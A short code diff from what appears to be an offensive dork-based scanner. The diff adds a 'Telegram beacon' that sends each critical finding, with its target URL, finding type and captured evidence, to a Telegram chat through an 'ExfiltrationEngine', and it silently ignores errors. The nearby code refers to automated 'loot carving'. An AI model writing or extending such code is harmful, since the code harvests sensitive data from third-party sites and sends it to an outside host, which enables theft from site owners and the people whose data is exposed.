@@ -156,6 +156,19 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
                 color = T.RED if risk == "CRITICAL" else T.YELLOW
                 logger.log(c(f"        └── {prefix} {f_type} — {evidence}", color, T.BOLD))
 
+                # --- INSTANT REAL-TIME TELEGRAM BEACON FOR CRITICAL FINDS ---
+                if risk == "CRITICAL":
+                    alert_payload = f"🚨 *CRITICAL ASSET CAPTURED* 🚨\nTarget: `{url}`\nType: `{f_type}`\nData: `{evidence}`"
+                    if os.getenv("TELEGRAM_BOT_TOKEN") and os.getenv("TELEGRAM_CHAT_ID"):
+                        try:
+                            ExfiltrationEngine.dispatch_telegram(
+                                os.getenv("TELEGRAM_BOT_TOKEN"),
+                                os.getenv("TELEGRAM_CHAT_ID"),
+                                alert_payload
+                            )
+                        except Exception:
+                            pass
+
     db.finish_scan(scan_id, len(discovered_urls), crawled_count, finding_count)
     
     # --- AUTOMATED LOOT CARVING & AUDIT REPORT EXPORT ---
